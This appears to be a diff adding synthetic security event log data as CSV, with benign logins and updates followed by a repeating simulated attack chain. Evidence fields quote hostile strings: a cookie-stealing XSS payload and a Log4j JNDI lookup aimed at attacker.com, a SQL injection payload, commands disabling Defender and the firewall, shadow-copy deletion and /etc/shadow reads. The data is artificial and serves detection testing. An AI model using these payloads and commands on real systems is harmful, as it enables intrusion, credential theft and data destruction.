@@ -1,0 +1,310 @@
+Timestamp,Sub-Category Indicator,User / Entity,Evidence Summary Details,Source IP,Destination IP
+2026-07-30 08:00:00,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:01:59,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:03:58,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:05:57,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_3.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:07:56,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:09:55,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:11:54,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:13:53,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:15:52,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_8.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:17:51,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:19:50,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:21:49,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:23:48,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:25:47,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_13.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:27:46,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:29:45,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:31:44,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:33:43,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:35:42,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_18.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:37:41,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:39:40,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:41:39,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:43:38,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:45:37,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_23.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:47:36,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:49:35,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 08:51:34,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 08:53:33,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 08:55:32,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_28.docx,127.0.0.1,127.0.0.1
+2026-07-30 08:57:31,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 08:59:30,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:01:29,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:03:28,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:05:27,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_33.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:07:26,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:09:25,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:11:24,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:13:23,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:15:22,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_38.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:17:21,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:19:20,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:21:19,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:23:18,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:25:17,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_43.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:27:16,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:29:15,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:31:14,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:33:13,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:35:12,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_48.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:37:11,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:39:10,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:41:09,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:43:08,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:45:07,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_53.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:47:06,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:49:05,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 09:51:04,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 09:53:03,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 09:55:02,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_58.docx,127.0.0.1,127.0.0.1
+2026-07-30 09:57:01,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 09:59:00,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:00:59,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:02:58,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:04:57,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_63.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:06:56,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:08:55,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:10:54,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:12:53,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:14:52,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_68.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:16:51,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:18:50,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:20:49,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:22:48,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:24:47,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_73.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:26:46,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:28:45,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:30:44,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:32:43,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:34:42,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_78.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:36:41,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:38:40,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:40:39,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:42:38,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:44:37,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_83.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:46:36,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:48:35,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 10:50:34,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 10:52:33,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 10:54:32,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_88.docx,127.0.0.1,127.0.0.1
+2026-07-30 10:56:31,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 10:58:30,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 11:00:29,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 11:02:28,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 11:04:27,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_93.docx,127.0.0.1,127.0.0.1
+2026-07-30 11:06:26,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 11:08:25,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 11:10:24,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 11:12:23,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 11:14:22,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_98.docx,127.0.0.1,127.0.0.1
+2026-07-30 11:16:21,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 11:18:20,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 11:20:19,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 11:22:18,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 11:24:17,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_103.docx,127.0.0.1,127.0.0.1
+2026-07-30 11:26:16,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 11:28:15,Successful Login,dhruva,User dhruva authenticated successfully via SSH/RDP session.,192.168.1.50,192.168.1.100
+2026-07-30 11:30:14,Browser Access,analyst,HTTP GET request to https://www.github.com/index,192.168.1.100,142.250.190.46
+2026-07-30 11:32:13,DNS Query,developer,Standard DNS A query for microsoft.com,192.168.1.100,8.8.8.8
+2026-07-30 11:34:12,File Open,admin_sarah,User opened document C:\Users\admin_sarah\Documents\Project_Report_108.docx,127.0.0.1,127.0.0.1
+2026-07-30 11:36:11,Windows Update,SYSTEM,Windows KB5034123 Update patch installed successfully,127.0.0.1,127.0.0.1
+2026-07-30 11:38:10,VPN Login,dhruva,User connected to Corporate OpenVPN Gateway,10.8.0.5,192.168.1.1
+2026-07-30 11:40:09,USB Connected,analyst,Removable USB Storage device attached (Kingston DataTraveler 32GB),127.0.0.1,127.0.0.1
+2026-07-30 11:42:08,Email Read,finance_user,Outlook Web App accessed inbox email msg_id_9921,192.168.1.100,13.107.42.14
+2026-07-30 11:44:07,Software Installation,developer,Clean installation of VS Code editor v1.85.1,127.0.0.1,127.0.0.1
+2026-07-30 11:46:06,VPN Login,dhruva,User connected to Corporate OpenVPN Gateway,10.8.0.5,192.168.1.1
+2026-07-30 11:48:05,USB Connected,analyst,Removable USB Storage device attached (Kingston DataTraveler 32GB),127.0.0.1,127.0.0.1
+2026-07-30 11:50:04,Email Read,finance_user,Outlook Web App accessed inbox email msg_id_9921,192.168.1.100,13.107.42.14
+2026-07-30 11:52:03,Software Installation,developer,Clean installation of VS Code editor v1.85.1,127.0.0.1,127.0.0.1
+2026-07-30 11:54:02,VPN Login,dhruva,User connected to Corporate OpenVPN Gateway,10.8.0.5,192.168.1.1
+2026-07-30 11:56:01,USB Connected,analyst,Removable USB Storage device attached (Kingston DataTraveler 32GB),127.0.0.1,127.0.0.1
+2026-07-30 11:58:00,Email Read,finance_user,Outlook Web App accessed inbox email msg_id_9921,192.168.1.100,13.107.42.14
+2026-07-30 11:59:59,Software Installation,developer,Clean installation of VS Code editor v1.85.1,127.0.0.1,127.0.0.1
+2026-07-30 12:01:58,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-123],192.168.1.100,198.51.100.15
+2026-07-30 12:03:57,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-124],127.0.0.1,127.0.0.1
+2026-07-30 12:05:56,Port Scanning,185.220.101.5,Nmap SYN stealth port scan probing ports 1-65535 on host DFIR-NODE-01 [Seq-125],185.220.101.5,192.168.1.100
+2026-07-30 12:07:55,Firewall Drop Event,185.220.101.5,Perimeter Firewall blocked incoming TCP connection attempt on port 22 [Seq-126],185.220.101.5,192.168.1.100
+2026-07-30 12:09:54,Failed Login Attempt,root,SSH authentication failure for invalid user root from IP 185.220.101.5 [Seq-127],185.220.101.5,192.168.1.100
+2026-07-30 12:11:53,Password Spraying,185.220.101.5,"Password spraying attack targeting accounts admin, postgres, oracle, developer [Seq-128]",185.220.101.5,192.168.1.100
+2026-07-30 12:13:52,Account Lockout,root,User root account locked after 5 consecutive failed login attempts [Seq-129],127.0.0.1,127.0.0.1
+2026-07-30 12:15:51,Successful Login Post Failure,root,SSH login accepted for root from attacker IP 185.220.101.5 after brute force [Seq-130],185.220.101.5,192.168.1.100
+2026-07-30 12:17:50,SQL Injection,185.220.101.5,"HTTP GET request containing SQLi payload: UNION SELECT null, username, password FROM users-- [Seq-131]",185.220.101.5,192.168.1.100
+2026-07-30 12:19:49,Cross Site Scripting (XSS),185.220.101.5,Reflected XSS payload injected: <script>document.location=http://attacker.com/steal?c=cookie</script> [Seq-132],185.220.101.5,192.168.1.100
+2026-07-30 12:21:48,Remote Code Execution (RCE),185.220.101.5,Log4j RCE exploit JNDI lookup attempt: ${jndi:ldap://attacker.com:1389/a} [Seq-133],185.220.101.5,192.168.1.100
+2026-07-30 12:23:47,PowerShell Encrypted Command,SYSTEM,Encoded PowerShell execution: powershell.exe -Enc ExecutionPolicy Bypass -WindowStyle Hidden [Seq-134],127.0.0.1,127.0.0.1
+2026-07-30 12:25:46,Suspicious Process Execution,dhruva,Process cmd.exe spawned payload.exe from C:\Windows\Temp directory [Seq-135],127.0.0.1,127.0.0.1
+2026-07-30 12:27:45,USB Malware Execution,analyst,AutoRun execution of BadUSB payload autorun.inf spawning Trojan.exe [Seq-136],127.0.0.1,127.0.0.1
+2026-07-30 12:29:44,Windows Defender Disabled,Administrator,Set-MpPreference -DisableRealtimeMonitoring $true executed by Administrator [Seq-137],127.0.0.1,127.0.0.1
+2026-07-30 12:31:43,Security Log Cleared,Administrator,Windows Security Audit Log event 1102: Log was cleared by Administrator [Seq-138],127.0.0.1,127.0.0.1
+2026-07-30 12:33:42,Firewall Disabled,SYSTEM,netsh advfirewall set allprofiles state off command executed [Seq-139],127.0.0.1,127.0.0.1
+2026-07-30 12:35:41,Privilege Escalation,root,Sudo execution: sudo /bin/bash granting root shell access to unprivileged session [Seq-140],127.0.0.1,127.0.0.1
+2026-07-30 12:37:40,Shadow File Tampering,root,Access to sensitive password file: cat /etc/shadow by root [Seq-141],127.0.0.1,127.0.0.1
+2026-07-30 12:39:39,Credential Theft LSASS Dump,SYSTEM,Process LSASS memory access read request by untrusted binary mimikatz.exe [Seq-142],127.0.0.1,127.0.0.1
+2026-07-30 12:41:38,Process Injection,SYSTEM,VirtualAlloc unbacked memory region injected into svchost.exe (PID 1284) [Seq-143],127.0.0.1,127.0.0.1
+2026-07-30 12:43:37,Trojan Payload Execution,SYSTEM,Trojan.Win32.Agent binary executed from C:\Users\Public\payload.exe [Seq-144],127.0.0.1,127.0.0.1
+2026-07-30 12:45:36,Spyware Activity,dhruva,Keylogger driver HookKeybd.sys capturing active keystrokes [Seq-145],127.0.0.1,127.0.0.1
+2026-07-30 12:47:35,Worm Propagation,SYSTEM,Worm network scanning probing port 445 (SMB EternalBlue exploit) [Seq-146],192.168.1.100,192.168.1.254
+2026-07-30 12:49:34,Rootkit Kernel Hook,Kernel,Direct Kernel Object Manipulation (DKOM) detected in System Service Descriptor Table [Seq-147],127.0.0.1,127.0.0.1
+2026-07-30 12:51:33,Registry Run Key Added,SYSTEM,Autostart Registry Modified: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\BackdoorPayload [Seq-148],127.0.0.1,127.0.0.1
+2026-07-30 12:53:32,Service Installation,SYSTEM,New Windows Service Installed: Name=PwnService Path=C:\Windows\Temp\payload.exe [Seq-149],127.0.0.1,127.0.0.1
+2026-07-30 12:55:31,Suspicious Scheduled Task,SYSTEM,Schtasks created task \Microsoft\Windows\MaintenanceScript executing backdoor.bat [Seq-150],127.0.0.1,127.0.0.1
+2026-07-30 12:57:30,Lateral Movement RDP,root,Outbound RDP session initiated from DFIR-NODE-01 to Domain Controller SRV-DC-01 [Seq-151],192.168.1.100,10.0.0.12
+2026-07-30 12:59:29,Insider Threat Data Access,finance_user,Mass download of confidential customer financial database records [Seq-152],192.168.1.100,10.0.0.50
+2026-07-30 13:01:28,Reverse Shell C2,SYSTEM,Outbound reverse shell TCP socket connection established to C2 server 185.220.101.5:4444 [Seq-153],192.168.1.100,185.220.101.5
+2026-07-30 13:03:27,Botnet Beaconing,SYSTEM,Periodic HTTP POST beaconing every 60 seconds to C2 botnet domain c2.darknet.com [Seq-154],192.168.1.100,45.33.32.156
+2026-07-30 13:05:26,DNS Tunneling,SYSTEM,High-entropy DNS query for encoded data: b32.exfil.attacker-c2.com [Seq-155],192.168.1.100,8.8.8.8
+2026-07-30 13:07:25,Ransomware Shadow Deletion,SYSTEM,vssadmin.exe delete shadows /all /quiet executed to destroy volume shadow copies [Seq-156],127.0.0.1,127.0.0.1
+2026-07-30 13:09:24,Ransomware File Encryption,SYSTEM,Bulk file extension changes to .locked across drive C:\ [Seq-157],127.0.0.1,127.0.0.1
+2026-07-30 13:11:23,Data Exfiltration HTTPS,SYSTEM,Outbound SSL/TLS exfiltration transfer of 18.5 MB payload exfiltrated_data.zip [Seq-158],192.168.1.100,198.51.100.42
+2026-07-30 13:13:22,TOR Dark Web Access,dhruva,Visit to Darknet marketplace portal http://silkroad3.onion.pet/login [Seq-159],192.168.1.100,185.220.101.5
+2026-07-30 13:15:21,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-160],192.168.1.100,198.51.100.15
+2026-07-30 13:17:20,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-161],127.0.0.1,127.0.0.1
+2026-07-30 13:19:19,Port Scanning,185.220.101.5,Nmap SYN stealth port scan probing ports 1-65535 on host DFIR-NODE-01 [Seq-162],185.220.101.5,192.168.1.100
+2026-07-30 13:21:18,Firewall Drop Event,185.220.101.5,Perimeter Firewall blocked incoming TCP connection attempt on port 22 [Seq-163],185.220.101.5,192.168.1.100
+2026-07-30 13:23:17,Failed Login Attempt,root,SSH authentication failure for invalid user root from IP 185.220.101.5 [Seq-164],185.220.101.5,192.168.1.100
+2026-07-30 13:25:16,Password Spraying,185.220.101.5,"Password spraying attack targeting accounts admin, postgres, oracle, developer [Seq-165]",185.220.101.5,192.168.1.100
+2026-07-30 13:27:15,Account Lockout,root,User root account locked after 5 consecutive failed login attempts [Seq-166],127.0.0.1,127.0.0.1
+2026-07-30 13:29:14,Successful Login Post Failure,root,SSH login accepted for root from attacker IP 185.220.101.5 after brute force [Seq-167],185.220.101.5,192.168.1.100
+2026-07-30 13:31:13,SQL Injection,185.220.101.5,"HTTP GET request containing SQLi payload: UNION SELECT null, username, password FROM users-- [Seq-168]",185.220.101.5,192.168.1.100
+2026-07-30 13:33:12,Cross Site Scripting (XSS),185.220.101.5,Reflected XSS payload injected: <script>document.location=http://attacker.com/steal?c=cookie</script> [Seq-169],185.220.101.5,192.168.1.100
+2026-07-30 13:35:11,Remote Code Execution (RCE),185.220.101.5,Log4j RCE exploit JNDI lookup attempt: ${jndi:ldap://attacker.com:1389/a} [Seq-170],185.220.101.5,192.168.1.100
+2026-07-30 13:37:10,PowerShell Encrypted Command,SYSTEM,Encoded PowerShell execution: powershell.exe -Enc ExecutionPolicy Bypass -WindowStyle Hidden [Seq-171],127.0.0.1,127.0.0.1
+2026-07-30 13:39:09,Suspicious Process Execution,dhruva,Process cmd.exe spawned payload.exe from C:\Windows\Temp directory [Seq-172],127.0.0.1,127.0.0.1
+2026-07-30 13:41:08,USB Malware Execution,analyst,AutoRun execution of BadUSB payload autorun.inf spawning Trojan.exe [Seq-173],127.0.0.1,127.0.0.1
+2026-07-30 13:43:07,Windows Defender Disabled,Administrator,Set-MpPreference -DisableRealtimeMonitoring $true executed by Administrator [Seq-174],127.0.0.1,127.0.0.1
+2026-07-30 13:45:06,Security Log Cleared,Administrator,Windows Security Audit Log event 1102: Log was cleared by Administrator [Seq-175],127.0.0.1,127.0.0.1
+2026-07-30 13:47:05,Firewall Disabled,SYSTEM,netsh advfirewall set allprofiles state off command executed [Seq-176],127.0.0.1,127.0.0.1
+2026-07-30 13:49:04,Privilege Escalation,root,Sudo execution: sudo /bin/bash granting root shell access to unprivileged session [Seq-177],127.0.0.1,127.0.0.1
+2026-07-30 13:51:03,Shadow File Tampering,root,Access to sensitive password file: cat /etc/shadow by root [Seq-178],127.0.0.1,127.0.0.1
+2026-07-30 13:53:02,Credential Theft LSASS Dump,SYSTEM,Process LSASS memory access read request by untrusted binary mimikatz.exe [Seq-179],127.0.0.1,127.0.0.1
+2026-07-30 13:55:01,Process Injection,SYSTEM,VirtualAlloc unbacked memory region injected into svchost.exe (PID 1284) [Seq-180],127.0.0.1,127.0.0.1
+2026-07-30 13:57:00,Trojan Payload Execution,SYSTEM,Trojan.Win32.Agent binary executed from C:\Users\Public\payload.exe [Seq-181],127.0.0.1,127.0.0.1
+2026-07-30 13:58:59,Spyware Activity,dhruva,Keylogger driver HookKeybd.sys capturing active keystrokes [Seq-182],127.0.0.1,127.0.0.1
+2026-07-30 14:00:58,Worm Propagation,SYSTEM,Worm network scanning probing port 445 (SMB EternalBlue exploit) [Seq-183],192.168.1.100,192.168.1.254
+2026-07-30 14:02:57,Rootkit Kernel Hook,Kernel,Direct Kernel Object Manipulation (DKOM) detected in System Service Descriptor Table [Seq-184],127.0.0.1,127.0.0.1
+2026-07-30 14:04:56,Registry Run Key Added,SYSTEM,Autostart Registry Modified: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\BackdoorPayload [Seq-185],127.0.0.1,127.0.0.1
+2026-07-30 14:06:55,Service Installation,SYSTEM,New Windows Service Installed: Name=PwnService Path=C:\Windows\Temp\payload.exe [Seq-186],127.0.0.1,127.0.0.1
+2026-07-30 14:08:54,Suspicious Scheduled Task,SYSTEM,Schtasks created task \Microsoft\Windows\MaintenanceScript executing backdoor.bat [Seq-187],127.0.0.1,127.0.0.1
+2026-07-30 14:10:53,Lateral Movement RDP,root,Outbound RDP session initiated from DFIR-NODE-01 to Domain Controller SRV-DC-01 [Seq-188],192.168.1.100,10.0.0.12
+2026-07-30 14:12:52,Insider Threat Data Access,finance_user,Mass download of confidential customer financial database records [Seq-189],192.168.1.100,10.0.0.50
+2026-07-30 14:14:51,Reverse Shell C2,SYSTEM,Outbound reverse shell TCP socket connection established to C2 server 185.220.101.5:4444 [Seq-190],192.168.1.100,185.220.101.5
+2026-07-30 14:16:50,Botnet Beaconing,SYSTEM,Periodic HTTP POST beaconing every 60 seconds to C2 botnet domain c2.darknet.com [Seq-191],192.168.1.100,45.33.32.156
+2026-07-30 14:18:49,DNS Tunneling,SYSTEM,High-entropy DNS query for encoded data: b32.exfil.attacker-c2.com [Seq-192],192.168.1.100,8.8.8.8
+2026-07-30 14:20:48,Ransomware Shadow Deletion,SYSTEM,vssadmin.exe delete shadows /all /quiet executed to destroy volume shadow copies [Seq-193],127.0.0.1,127.0.0.1
+2026-07-30 14:22:47,Ransomware File Encryption,SYSTEM,Bulk file extension changes to .locked across drive C:\ [Seq-194],127.0.0.1,127.0.0.1
+2026-07-30 14:24:46,Data Exfiltration HTTPS,SYSTEM,Outbound SSL/TLS exfiltration transfer of 18.5 MB payload exfiltrated_data.zip [Seq-195],192.168.1.100,198.51.100.42
+2026-07-30 14:26:45,TOR Dark Web Access,dhruva,Visit to Darknet marketplace portal http://silkroad3.onion.pet/login [Seq-196],192.168.1.100,185.220.101.5
+2026-07-30 14:28:44,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-197],192.168.1.100,198.51.100.15
+2026-07-30 14:30:43,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-198],127.0.0.1,127.0.0.1
+2026-07-30 14:32:42,Port Scanning,185.220.101.5,Nmap SYN stealth port scan probing ports 1-65535 on host DFIR-NODE-01 [Seq-199],185.220.101.5,192.168.1.100
+2026-07-30 14:34:41,Firewall Drop Event,185.220.101.5,Perimeter Firewall blocked incoming TCP connection attempt on port 22 [Seq-200],185.220.101.5,192.168.1.100
+2026-07-30 14:36:40,Failed Login Attempt,root,SSH authentication failure for invalid user root from IP 185.220.101.5 [Seq-201],185.220.101.5,192.168.1.100
+2026-07-30 14:38:39,Password Spraying,185.220.101.5,"Password spraying attack targeting accounts admin, postgres, oracle, developer [Seq-202]",185.220.101.5,192.168.1.100
+2026-07-30 14:40:38,Account Lockout,root,User root account locked after 5 consecutive failed login attempts [Seq-203],127.0.0.1,127.0.0.1
+2026-07-30 14:42:37,Successful Login Post Failure,root,SSH login accepted for root from attacker IP 185.220.101.5 after brute force [Seq-204],185.220.101.5,192.168.1.100
+2026-07-30 14:44:36,SQL Injection,185.220.101.5,"HTTP GET request containing SQLi payload: UNION SELECT null, username, password FROM users-- [Seq-205]",185.220.101.5,192.168.1.100
+2026-07-30 14:46:35,Cross Site Scripting (XSS),185.220.101.5,Reflected XSS payload injected: <script>document.location=http://attacker.com/steal?c=cookie</script> [Seq-206],185.220.101.5,192.168.1.100
+2026-07-30 14:48:34,Remote Code Execution (RCE),185.220.101.5,Log4j RCE exploit JNDI lookup attempt: ${jndi:ldap://attacker.com:1389/a} [Seq-207],185.220.101.5,192.168.1.100
+2026-07-30 14:50:33,PowerShell Encrypted Command,SYSTEM,Encoded PowerShell execution: powershell.exe -Enc ExecutionPolicy Bypass -WindowStyle Hidden [Seq-208],127.0.0.1,127.0.0.1
+2026-07-30 14:52:32,Suspicious Process Execution,dhruva,Process cmd.exe spawned payload.exe from C:\Windows\Temp directory [Seq-209],127.0.0.1,127.0.0.1
